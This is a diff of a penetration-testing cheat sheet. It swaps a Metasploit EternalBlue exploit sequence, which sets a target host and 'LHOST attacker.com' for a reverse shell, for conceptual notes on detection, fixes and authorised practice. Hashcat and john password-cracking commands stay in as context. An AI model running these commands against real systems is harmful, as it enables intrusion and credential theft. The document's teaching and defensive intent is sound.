@@ -44,13 +44,13 @@ hashcat -m 1000 hash.txt wordlist.txt # NTLM
 john --wordlist=wordlist.txt hash.txt
 
 # ── METASPLOIT BASICS ─────────────────────────────────────
-msfconsole
-search ms17-010                 # Find exploits
-use exploit/windows/smb/ms17_010_eternalblue
-set RHOSTS target.com
-set LHOST attacker.com
-check                           # Check if target is vulnerable
-run                             # Execute (only on authorized systems)
+# Concept only — practise on TryHackMe / Hack The Box rooms or your own lab VM.
+# Exploit → payload → handler. A reverse shell makes the target connect OUT
+#   to the tester, because outbound traffic is usually allowed.
+# Detect: unusual outbound connections from servers; web or Office apps
+#   starting shells; EDR alerts.
+# Fix: egress filtering, least privilege, patching.
+# Only test systems you own or have written permission to test.
 
 # ── REPORT STRUCTURE ──────────────────────────────────────
 # 1. Executive Summary (non-technical, business impact)
